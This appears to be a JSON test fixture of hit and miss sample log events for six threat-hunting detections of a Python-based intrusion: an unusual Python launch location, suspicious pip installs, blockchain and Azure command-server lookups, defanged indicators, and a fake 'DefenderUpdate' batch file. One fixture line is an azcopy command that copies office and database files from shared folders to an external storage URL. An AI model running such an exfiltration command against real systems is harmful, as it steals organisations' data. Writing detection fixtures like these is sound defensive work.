@@ -1,0 +1,440 @@
+{
+ "H1": {
+  "hit": [
+   {
+    "name": "new version",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "pythonw.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qk3vz9abc\\pythonw.exe",
+      "process.command_line": "\"C:\\Users\\ana\\AppData\\Local\\qk3vz9abc\\pythonw.exe\" \"C:\\Users\\ana\\AppData\\Local\\qk3vz9abc\\nn.py\""
+     }
+    ]
+   },
+   {
+    "name": "August version",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "svchost.exe",
+      "process.parent.executable": "C:\\Windows\\svchost.exe",
+      "process.name": "pythonw.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Roaming\\a1b2c3d4e5f6a7b8\\fl\\ang\\pythonw.exe",
+      "process.command_line": "pythonw.exe C:\\Users\\ana\\AppData\\Roaming\\a1b2c3d4e5f6a7b8\\fl\\ang\\ss.py"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "installed and Store Python",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\Programs\\Python\\Python313\\python.exe",
+      "process.command_line": "python.exe app.py"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\Microsoft\\WindowsApps\\python.exe",
+      "process.command_line": "python.exe -m http.server"
+     }
+    ]
+   },
+   {
+    "name": "nn.py from the Store Python",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\Microsoft\\WindowsApps\\python.exe",
+      "process.command_line": "python.exe nn.py"
+     }
+    ],
+    "esql_only": true
+   }
+  ]
+ },
+ "H2": {
+  "hit": [
+   {
+    "name": "full command",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "azcopy.exe",
+      "process.executable": "C:\\Users\\ana\\Downloads\\azcopy.exe",
+      "process.command_line": "azcopy.exe copy \"C:\\Shares\" \"https://store.example.test/c?sp=racwl\" --include-pattern \"*.pst;*.pdf;*.xlsx;*.sql;*.bak;*.qbw;*.qbb;*.dwg\" --include-after 2019-01-01T00:00:00Z --recursive --overwrite=false"
+     }
+    ]
+   },
+   {
+    "name": "other date, same file types",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "azcopy.exe",
+      "process.executable": "C:\\Users\\ana\\Downloads\\azcopy.exe",
+      "process.command_line": "azcopy.exe copy \"C:\\Shares\" \"https://store.example.test/c?sp=racwl\" --include-pattern \"*.pst;*.pdf;*.xlsx;*.sql;*.bak;*.qbw;*.qbb;*.dwg\" --recursive"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal backup",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "azcopy.exe",
+      "process.executable": "C:\\Users\\ana\\Downloads\\azcopy.exe",
+      "process.command_line": "azcopy.exe copy \"D:\\Backup\" \"https://store.example.test/c?sp=racwl\" --include-pattern \"*.bak\" --recursive"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "azcopy.exe",
+      "process.executable": "C:\\Users\\ana\\Downloads\\azcopy.exe",
+      "process.command_line": "azcopy.exe copy \"D:\\Web\" \"https://store.example.test/c?sp=racwl\" --include-after 2026-12-01T00:00:00Z"
+     }
+    ]
+   }
+  ]
+ },
+ "H3": {
+  "hit": [
+   {
+    "name": "batch script saved",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\Users\\Public\\Downloads\\DefenderUpdate.bat",
+      "file.name": "DefenderUpdate.bat",
+      "process.name": "curl.exe"
+     }
+    ]
+   },
+   {
+    "name": "installer saved and started",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\Users\\ana\\Downloads\\wmbupd.msi",
+      "file.name": "wmbupd.msi",
+      "process.name": "chrome.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "msiexec.exe",
+      "process.executable": "C:\\Windows\\System32\\msiexec.exe",
+      "process.command_line": "msiexec.exe /i C:\\Users\\ana\\Downloads\\wmbupd.msi"
+     }
+    ]
+   },
+   {
+    "name": "server name file",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\Users\\ana\\AppData\\Local\\qk3vz9abc\\ML.txt",
+      "file.name": "ML.txt",
+      "process.name": "python.exe"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal files",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\Users\\ana\\AppData\\Local\\Temp\\notes.txt",
+      "file.name": "notes.txt",
+      "process.name": "cmd.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "file.path": "C:\\Projects\\nn\\train.py",
+      "file.name": "train.py",
+      "process.name": "code.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "msiexec.exe",
+      "process.executable": "C:\\Windows\\System32\\msiexec.exe",
+      "process.command_line": "msiexec.exe /i C:\\Users\\ana\\Downloads\\7z.msi"
+     }
+    ]
+   }
+  ]
+ },
+ "H4": {
+  "hit": [
+   {
+    "name": "all in one command",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\python.exe",
+      "process.command_line": "python.exe -m pip install pythonnet pywin32 pywinpty websockets web3"
+     }
+    ]
+   },
+   {
+    "name": "one by one",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\python.exe",
+      "process.command_line": "python.exe -m pip install web3"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\python.exe",
+      "process.command_line": "python.exe -m pip install pywinpty"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\python.exe",
+      "process.command_line": "python.exe -m pip install pywin32"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal install",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\python.exe",
+      "process.command_line": "python.exe -m pip install requests pandas"
+     }
+    ]
+   },
+   {
+    "name": "blockchain developer",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\python.exe",
+      "process.command_line": "python.exe -m pip install web3"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\python.exe",
+      "process.command_line": "python.exe -m pip install eth-account"
+     }
+    ],
+    "esql_only": true
+   }
+  ]
+ },
+ "H5": {
+  "hit": [
+   {
+    "name": "test network",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "pythonw.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\pythonw.exe",
+      "dns.question.name": "rpc.sepolia.example.test"
+     }
+    ]
+   },
+   {
+    "name": "Azure host",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\python.exe",
+      "dns.question.name": "@refang:box1.centralus.cloudapp.azure[.]com"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "browser and package index",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "chrome.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\chrome.exe",
+      "dns.question.name": "rpc.sepolia.example.test"
+     },
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\python.exe",
+      "dns.question.name": "@refang:pypi[.]org"
+     },
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "python.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\qwertyuio\\python.exe",
+      "dns.question.name": "@refang:login.microsoftonline[.]com"
+     }
+    ]
+   }
+  ]
+ },
+ "H6": {
+  "hit": [
+   {
+    "name": "command server",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "ws1",
+      "dns.question.name": "@refang:updapi.centralus.cloudapp.azure[.]com"
+     }
+    ]
+   },
+   {
+    "name": "storage host in proxy",
+    "events": [
+     {
+      "_index": "logs-squid.log-*",
+      "source.ip": "10.1.1.5",
+      "url.domain": "@refang:tracemesh.blob.core.windows[.]net"
+     }
+    ]
+   },
+   {
+    "name": "address",
+    "events": [
+     {
+      "_index": "logs-panw.panos-*",
+      "source.ip": "10.1.1.5",
+      "destination.ip": "@refang:216.245.184[.]11"
+     }
+    ]
+   },
+   {
+    "name": "installer hash",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "ws1",
+      "file.hash.sha256": "e448c68fe2f59aa63f398dfb2796e2b6e9b67a80e09e49cfec6e9a065b68244e"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "your own storage account",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "ws1",
+      "dns.question.name": "@refang:contosofiles.blob.core.windows[.]net"
+     }
+    ]
+   }
+  ]
+ }
+}
